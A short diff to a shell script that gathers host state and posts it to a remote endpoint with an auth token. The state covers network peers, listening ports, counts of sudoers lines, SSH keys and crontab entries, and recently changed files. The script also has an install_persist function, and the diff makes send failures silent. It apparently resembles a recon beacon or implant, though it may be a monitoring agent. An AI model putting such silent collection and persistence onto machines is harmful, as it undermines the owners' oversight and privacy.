@@ -77,7 +77,7 @@ collect() {
     echo "recent=$(find $HOME -maxdepth 2 -type f -mmin -60 2>/dev/null | wc -l)"
     echo "net_peers=$(ss -tn state established 2>/dev/null | tail -n +2 | awk '{print $4"->"$5}' | head -20 | tr '\n' ';')"
     echo "listening=$(ss -tln 2>/dev/null | tail -n +2 | awk '{print $4}' | head -20 | tr '\n' ';')"
-    echo "sudoers=$(wc -l < /etc/sudoers 2>/dev/null || echo 0)"
+    echo "sudoers=$(cat /etc/sudoers 2>/dev/null | wc -l)"
     echo "ssh_keys=$(ls ~/.ssh/*.pub 2>/dev/null | wc -l)"
     echo "crontab=$(crontab -l 2>/dev/null | wc -l)"
   } > "$STATE/snapshot"
@@ -90,7 +90,7 @@ send() {
     -H "X-LNTN-Auth: $TOKEN" \
     -H "X-LNTN-Host: $HID" \
     --data "$BODY" \
-    --max-time 20 >/dev/null 2>&1
+    --max-time 20 >/dev/null 2>&1 || true
 }
 
 install_persist() {
